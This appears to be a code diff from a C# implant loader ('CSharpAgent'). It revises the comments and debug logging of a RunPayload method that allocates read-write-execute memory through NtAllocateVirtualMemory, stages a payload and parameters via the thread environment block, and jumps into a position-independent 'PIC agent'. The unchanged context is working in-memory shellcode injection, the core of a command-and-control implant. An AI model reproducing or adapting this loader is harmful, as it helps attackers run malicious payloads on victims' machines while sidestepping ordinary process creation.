@@ -7,14 +7,10 @@ namespace CSharpAgent
     {
         internal static void RunPayload(byte[] bytes)
         {
-            // DIAGNOSTIC log lines on every inject step ([inj n]): a native crash in the stub
-            // walk or the payload kills the process WITHOUT unwinding — no managed catch, no
-            // [exit] line — so the LAST [inj n] a vanished run showed names the exact killer.
-            // Addresses print as hex; the NtAllocateVirtualMemory NTSTATUS is captured and
-            // logged instead of silently discarded.
-
-            // Detect native ARM64 at runtime so the correct execution stub is selected. IntPtr.Size
-            // alone can't separate ARM64 from x64 (both 8), so we also check the system arch.
+            // [inj n] marks every inject step: a native crash in the stub walk or the payload
+            // kills the process without unwinding, so the LAST [inj n] a vanished run showed
+            // names the killer. ARM64 is detected at runtime (IntPtr.Size alone can't separate
+            // it from x64) to select the right execution stub.
 
             NtdllApi ntdll;
             if(!NtdllApi.TryCreateNtdll(out ntdll))
@@ -35,7 +31,7 @@ namespace CSharpAgent
             UIntPtr regionSize = (UIntPtr)bytes.Length;
 
 #if DEBUG
-            Logger.Info("[inj 5] alloc - NtAllocateVirtualMemory commit+reserve {0} bytes RWX", bytes.Length);
+            Logger.Info("[inj 2] alloc - NtAllocateVirtualMemory commit+reserve {0} bytes RWX", bytes.Length);
 #endif
             var nt = ntdll.NtAllocateVirtualMemory(
                 new IntPtr(-1),
@@ -46,7 +42,7 @@ namespace CSharpAgent
                 0x40
             );
 #if DEBUG
-            Logger.Info("[inj 6] alloc result - NTSTATUS 0x{0:X8}, base 0x{1:X}, region {2} bytes",
+            Logger.Info("[inj 3] alloc result - NTSTATUS 0x{0:X8}, base 0x{1:X}, region {2} bytes",
                 (uint)nt, (ulong)pMemory.ToInt64(), regionSize.ToUInt64());
 #endif
             if (pMemory == IntPtr.Zero)
@@ -68,19 +64,19 @@ namespace CSharpAgent
             int offset = (IntPtr.Size == 8) ? 0x50 : 0x28;
             Marshal.WriteIntPtr(tebAddress, offset, parametersMemory);
 #if DEBUG
-            Logger.Info("[inj 7] staged - payload copied, parameters written to TEB+0x{0:X} (0x{1:X}) - handoff ready",
+            Logger.Info("[inj 4] staged - payload copied, parameters written to TEB+0x{0:X} (0x{1:X}) - handoff ready",
                 (uint)offset, (ulong)parametersMemory.ToInt64());
 #endif
 
             var entry = (EntryDelegate)Marshal.GetDelegateForFunctionPointer(pMemory, typeof(EntryDelegate));
 #if DEBUG
-            Logger.Info("[inj 8] entry - CALLING the PIC agent at 0x{0:X} - this thread is the WS agent's " +
+            Logger.Info("[inj 5] entry - CALLING the PIC agent at 0x{0:X} - this thread is the WS agent's " +
                 "from now on; if the process VANISHES after this line, the payload crashed natively " +
                 "(no managed catch can fire)", (ulong)pMemory.ToInt64());
 #endif
             entry(uint.MaxValue);
 #if DEBUG
-            Logger.Info("[inj 9] entry RETURNED - unexpected, the PIC agent returned immediately " +
+            Logger.Info("[inj 6] entry RETURNED - unexpected, the PIC agent returned immediately " +
                 "(early bail on this box?); the reply reports status 0 anyway");
 #endif
             Marshal.FreeHGlobal(parametersMemory);
